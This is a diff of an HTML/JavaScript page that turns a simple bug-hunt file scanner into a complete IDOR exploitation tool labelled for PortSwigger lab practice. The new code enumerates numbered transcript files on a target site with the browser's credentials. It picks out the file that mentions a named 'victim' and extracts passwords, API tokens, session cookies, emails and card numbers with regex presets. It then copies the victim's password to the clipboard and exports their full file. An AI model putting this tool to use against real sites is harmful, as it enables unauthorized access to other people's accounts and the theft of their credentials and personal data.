@@ -1,84 +1,231 @@
 <!DOCTYPE html>
-<html>
+<html lang="en">
 <head>
-<meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Bug Hunt - File Finder</title>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>IDOR Demo - Full 5</title>
 <style>
-body{font-family:Arial;padding:20px;background:#f4f4f4}
-.card{max-width:680px;margin:auto;background:white;padding:20px;border-radius:12px}
-input,textarea{width:100%;padding:10px;margin:8px 0;box-sizing:border-box}
-button{padding:10px 14px;border:0;border-radius:8px;background:#222;color:white;cursor:pointer;margin-right:5px}
-pre{background:#111;color:#0f0;padding:12px;border-radius:8px;white-space:pre-wrap;word-break:break-all}
-small{color:#666}
+  body{font-family:system-ui,sans-serif;background:#0f172a;color:#e2e8f0;padding:16px;max-width:900px;margin:auto}
+  h1{font-size:22px} h2{font-size:16px;margin-top:24px}
+  .card{background:#1e293b;border:1px solid #334155;border-radius:12px;padding:14px;margin-bottom:14px}
+  label{font-size:13px;color:#94a3b8;display:block;margin:8px 0 4px}
+  input,textarea{width:100%;background:#0f172a;border:1px solid #334155;color:#fff;border-radius:8px;padding:10px;box-sizing:border-box}
+  textarea{min-height:70px}
+  button{background:#38bdf8;color:#000;border:0;border-radius:8px;padding:10px 14px;font-weight:700;cursor:pointer;margin:4px 4px 0 0}
+  button.secondary{background:#334155;color:#fff}
+  .preset{background:#0ea5e9}
+  .copyBtn{background:#22c55e}
+  table{width:100%;border-collapse:collapse;font-size:13px;margin-top:10px}
+  th,td{border-bottom:1px solid #334155;padding:8px;text-align:left;vertical-align:top}
+  .hit{background:#fef08a;color:#000;padding:2px 4px;border-radius:4px}
+  .log{white-space:pre-wrap;background:#020617;padding:10px;border-radius:8px;font-size:12px;max-height:300px;overflow:auto}
+  .small{font-size:12px;color:#94a3b8}
 </style>
 </head>
 <body>
+<h1>IDOR Demo - Full Tool</h1>
+<p class="small">For PortSwigger labs only. Type victim name yourself, fetch range, find secret.</p>
+
 <div class="card">
-<h2>Bug Hunt - File Finder</h2>
-<p>Generic tool for any IDOR / leaked file / log task.</p>
+  <h2>1. Target + Victim + Cookie</h2>
+  <label>Base URL - must end with / e.g. https://YOUR-LAB.web-security-academy.net/download-transcript/</label>
+  <input id="baseUrl" placeholder="https://0ac80054....web-security-academy.net/download-transcript/">
+  <label>Victim Name - TYPE IT YOURSELF (e.g. Carlos, Alice, admin)</label>
+  <input id="victimName" placeholder="Type victim name here - e.g. Carlos">
+  <label>Cookie (optional) - copy from DevTools &gt; Application &gt; Cookies</label>
+  <textarea id="cookie" placeholder="session=abc123..."></textarea>
+  <label>Range</label>
+  <div style="display:flex;gap:8px">
+    <input id="from" type="number" value="1">
+    <input id="to" type="number" value="20">
+  </div>
+  <button onclick="fetchAll()">1. Fetch All (Auto-Fetcher)</button>
+  <button class="secondary" onclick="clearAll()">Clear</button>
+  <p class="small" id="status">Ready.</p>
+</div>
 
-<h3>1. IDOR Link Generator</h3>
-<input id="base" value="https://example.com/download-transcript/" placeholder="Base URL ending with /">
-<input id="start" value="1"><input id="end" value="20">
-<button onclick="gen()">Generate Links</button>
-<div id="links"></div>
+<div class="card">
+  <h2>2. Auto-Name Finder</h2>
+  <p class="small">After fetch, this auto-detects who is in each file using YOUR victim name.</p>
+  <div id="names">No files fetched yet.</div>
+</div>
 
-<h3>2. Drop Files To Analyze</h3>
-<input type="file" id="files" multiple accept=".txt,.log,.json,.csv,.xml">
-<input id="keys" value="password, passwd, api_key, secret, token, auth, credential, private_key">
-<p><b>Custom Regex:</b><br><small>Try: flag\{.*?\} or (?i)password\s*[:=]\s*\S+ or admin.*</small></p>
-<input id="regex" value="flag\{.*?\}" placeholder="Your custom regex, e.g. flag\{.*?\}">
-<button onclick="scan()">Search Files</button>
-<div id="out"></div>
+<div class="card">
+  <h2>3. Secret Finder Presets</h2>
+  <button class="preset" onclick="runPreset('password')">Password</button>
+  <button class="copyBtn" onclick="copyPassword()">📋 Copy Password</button>
+  <button class="preset" onclick="runPreset('token')">API Key / Token</button>
+  <button class="preset" onclick="runPreset('email')">Email</button>
+  <button class="preset" onclick="runPreset('card')">Credit Card</button>
+  <button class="preset" onclick="runPreset('session')">Session / Cookie</button>
+  <button class="preset" onclick="runPresetVictim()">Victim Only</button>
+  <label>Custom Regex</label>
+  <input id="customRegex" placeholder="password">
+  <button onclick="runCustom()">Search Custom</button>
+  <div id="results"></div>
+</div>
 
-<h3>3. Decoder</h3>
-<textarea id="enc" placeholder="Paste encoded string..."></textarea>
-<button onclick="decodeIt()">Decode Base64 / Hex / URL</button>
-<pre id="dec">Decoded output here...</pre>
+<div class="card">
+  <h2>4. Drop Files (Old Way Still Works)</h2>
+  <input type="file" id="fileInput" multiple accept=".txt,.log,.html">
+  <p class="small">Drop downloaded .txt files if fetch is blocked by CORS. They will be added to the same list.</p>
+</div>
+
+<div class="card">
+  <h2>5. Export Report</h2>
+  <button onclick="exportReport()">Export Findings (.txt)</button>
+  <div class="log" id="log">Log will appear here...</div>
 </div>
 
 <script>
-function gen(){
-  let base=document.getElementById('base').value;
-  let s=parseInt(document.getElementById('start').value)||1;
-  let e=parseInt(document.getElementById('end').value)||20;
-  let d=document.getElementById('links'); d.innerHTML="";
-  for(let i=s;i<=e;i++){ d.innerHTML+=`<a href="${base}${i}.txt" target="_blank">Check ID ${i}</a><br>`; }
-}
-async function scan(){
-  let files=document.getElementById('files').files;
-  let keys=document.getElementById('keys').value.toLowerCase().split(',').map(s=>s.trim());
-  let regexStr=document.getElementById('regex').value.trim();
-  let out=document.getElementById('out'); out.innerHTML="";
-  if(!files.length){out.innerHTML="Select files first";return;}
-  let customRe=null;
-  try{ if(regexStr) customRe=new RegExp(regexStr,'gi'); }catch(e){ out.innerHTML="Bad regex: "+e.message; return; }
+let files = [];
+let findings = [];
 
-  for(let f of files){
-    let text=await f.text();
-    let hits=[];
-    text.split('\n').forEach(line=>{
-      if(keys.some(k=>line.toLowerCase().includes(k))) hits.push(line);
-    });
-    // custom regex matches
-    if(customRe){
-      let m=text.match(customRe);
-      if(m) hits.push("--- CUSTOM REGEX MATCHES ---", ...[...new Set(m)].slice(0,30));
-    }
-    // built-in patterns
-    let patterns=text.match(/[a-zA-Z0-9._%+-]+@[a-z0-9.-]+\.[a-z]{2,}|eyJ[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+|sk-[A-Za-z0-9]{10,}|AKIA[A-Z0-9]{16}|[A-Za-z0-9_\-]{32,}/g);
-    if(patterns) hits.push("--- PATTERNS FOUND ---", ...[...new Set(patterns)].slice(0,20));
-    out.innerHTML+=`<h3>${f.name} - ${hits.length} hits</h3><pre>${hits.join('\n')||'No matches'}</pre>`;
+const PRESETS = {
+  password: /pass(word|wd)?\s*[:=]\s*.{3,80}/gi,
+  token: /(api[_-]?key|token|secret|bearer)\s*[:=]\s*['"]?[A-Za-z0-9\-_\.]{10,}/gi,
+  email: /[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}/g,
+  card: /\b(?:\d[ -]*?){13,19}\b/g,
+  session: /(session|cookie|PHPSESSID|JSESSIONID)\s*[:=]\s*[A-Za-z0-9\-_\.]{8,}/gi
+};
+
+function getVictim(){
+  return (document.getElementById('victimName').value.trim() || '').toString();
+}
+function getVictimRegex(flags){
+  const v = getVictim();
+  if(!v) return null;
+  const escaped = v.replace(/[.*+?^${}()|[\]\\]/g,'\\$&');
+  return new RegExp(escaped, flags || 'i');
+}
+function log(m){ document.getElementById('log').textContent += "\n" + m; }
+function setStatus(m){ document.getElementById('status').textContent = m; }
+
+async function fetchAll(){
+  const base = document.getElementById('baseUrl').value.trim();
+  const from = parseInt(document.getElementById('from').value)||1;
+  const to = parseInt(document.getElementById('to').value)||20;
+  const cookie = document.getElementById('cookie').value.trim();
+  if(!base){ alert('Paste Base URL first'); return; }
+  if(!getVictim()){ alert('Type victim name first'); return; }
+  files = []; findings = [];
+  setStatus(`Fetching ${from} to ${to}...`);
+  log(`--- Fetch ${from}-${to} from ${base} | Victim: ${getVictim()} ---`);
+  for(let i=from;i<=to;i++){
+    const url = base + (base.endsWith('/')?'':'/') + i + '.txt';
+    try{
+      const headers = {};
+      if(cookie) headers['X-Cookie-Hint'] = cookie;
+      const res = await fetch(url, {credentials:'include', headers});
+      if(!res.ok){ log(`${i}.txt -> ${res.status} Not Found`); continue; }
+      const text = await res.text();
+      files.push({id:i, name:`${i}.txt`, text, status:res.status});
+      log(`${i}.txt -> OK (${text.length} chars)`);
+    }catch(e){ log(`${i}.txt -> FETCH BLOCKED (CORS). Download manually and use Drop Files. Error: ${e.message}`); }
   }
+  setStatus(`Done. Got ${files.length} files.`);
+  renderNames();
 }
-function decodeIt(){
-  let s=document.getElementById('enc').value.trim();
-  let r=[];
-  try{r.push("Base64: "+atob(s));}catch(e){}
-  try{r.push("URL: "+decodeURIComponent(s));}catch(e){}
-  try{if(/^[0-9a-fA-F\s]+$/.test(s)) r.push("Hex: "+s.replace(/\s/g,'').match(/.{1,2}/g).map(h=>String.fromCharCode(parseInt(h,16))).join(''));}catch(e){}
-  document.getElementById('dec').innerText=r.join('\n\n')||"Could not decode";
+
+function renderNames(){
+  if(!files.length){ document.getElementById('names').innerHTML='No files.'; return; }
+  const victimRe = getVictimRegex('i');
+  let html = '<table><tr><th>File</th><th>Who / First Line</th><th>Length</th></tr>';
+  files.forEach(f=>{
+    const first = f.text.split('\n').find(l=>l.trim()) || '';
+    let who = 'Unknown';
+    if(victimRe && victimRe.test(f.text)) who = '⭐ ' + getVictim().toUpperCase();
+    else if(/hal pline/i.test(f.text)) who = 'Hal Pline (You)';
+    else if(first) who = first.slice(0,80);
+    html += `<tr><td>${f.name}</td><td><b>${who}</b><br><span class="small">${escapeHtml(first.slice(0,120))}</span></td><td>${f.text.length}</td></tr>`;
+  });
+  html += '</table>';
+  document.getElementById('names').innerHTML = html;
 }
+
+function escapeHtml(s){ return s.replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c])); }
+
+function runPreset(key){
+  const re = PRESETS[key];
+  searchWith(re, key);
+}
+function runPresetVictim(){
+  const v = getVictim();
+  if(!v){ alert('Type victim name first'); return; }
+  searchWith(getVictimRegex('gi'), 'Victim: ' + v);
+}
+function runCustom(){
+  const pat = document.getElementById('customRegex').value.trim() || 'password';
+  try{ searchWith(new RegExp(pat,'gi'), pat); }catch(e){ alert('Bad regex: '+e.message); }
+}
+function searchWith(re, label){
+  findings = [];
+  let html = `<h3>Results: ${escapeHtml(label)}</h3>`;
+  if(!files.length){ html += '<p>No files. Fetch or drop files first.</p>'; document.getElementById('results').innerHTML=html; return; }
+  files.forEach(f=>{
+    const matches = [...f.text.matchAll(new RegExp(re.source, 'gi'))];
+    if(matches.length){
+      matches.forEach(m=>{
+        const start = Math.max(0, m.index-60);
+        const snippet = f.text.slice(start, m.index+120);
+        findings.push({file:f.name, match:m[0], snippet});
+        html += `<p><b>${f.name}</b>: <span class="hit">${escapeHtml(m[0])}</span><br><span class="small">${escapeHtml(snippet)}</span></p>`;
+      });
+      log(`Found ${matches.length} in ${f.name} for ${label}`);
+    }
+  });
+  if(!findings.length) html += '<p>No matches.</p>';
+  document.getElementById('results').innerHTML = html;
+}
+
+function copyPassword(){
+  if(!files.length){ alert('Fetch files first'); return; }
+  const victimRe = getVictimRegex('i');
+  let targetFiles = victimRe ? files.filter(f => victimRe.test(f.text)) : [];
+  if(!targetFiles.length) targetFiles = files;
+  for(const f of targetFiles){
+    const m = f.text.match(/pass(word|wd)?\s*[:=]\s*['"]?([^\s'"<\n\r]+)/i);
+    if(m){
+      const pwd = m[2];
+      navigator.clipboard.writeText(pwd).then(()=>{
+        alert('Copied from ' + f.name + ': ' + pwd);
+        log('Copied password from ' + f.name);
+      }).catch(()=>{ prompt('Copy this password:', pwd); });
+      return;
+    }
+    const line = f.text.split('\n').find(l => /password/i.test(l));
+    if(line){ prompt('Copy password line:', line.trim()); return; }
+  }
+  alert('No password found. Click Password preset first to see if it exists.');
+}
+
+document.getElementById('fileInput').addEventListener('change', async e=>{
+  for(const file of e.target.files){
+    const text = await file.text();
+    const id = file.name.replace('.txt','');
+    files.push({id, name:file.name, text, status:200});
+    log(`Dropped ${file.name} (${text.length} chars)`);
+  }
+  renderNames();
+});
+
+function exportReport(){
+  const victim = getVictim() || 'victim';
+  const victimRe = getVictimRegex('i');
+  let out = 'IDOR FINDINGS REPORT\n====================\n\n';
+  out += `Base: ${document.getElementById('baseUrl').value}\nVictim: ${victim}\nFiles: ${files.length}\n\n`;
+  files.forEach(f=>{ out += `${f.name} - ${f.text.length} chars - ${victimRe && victimRe.test(f.text)?victim.toUpperCase():''}\n`; });
+  out += '\n--- FINDINGS ---\n';
+  if(!findings.length) out += 'No findings yet. Run a preset first.\n';
+  findings.forEach(f=>{ out += `\n[${f.file}] ${f.match}\n${f.snippet}\n`; });
+  out += '\n--- FULL VICTIM FILE ---\n';
+  const victimFile = victimRe ? files.find(f=>victimRe.test(f.text)) : null;
+  if(victimFile) out += victimFile.text.slice(0,4000);
+  const blob = new Blob([out], {type:'text/plain'});
+  const a = document.createElement('a');
+  a.href = URL.createObjectURL(blob); a.download='idor-findings.txt'; a.click();
+}
+function clearAll(){ files=[]; findings=[]; document.getElementById('results').innerHTML=''; document.getElementById('names').innerHTML='No files fetched yet.'; document.getElementById('log').textContent='Cleared.'; setStatus('Ready.'); }
 </script>
 </body>
 </html>
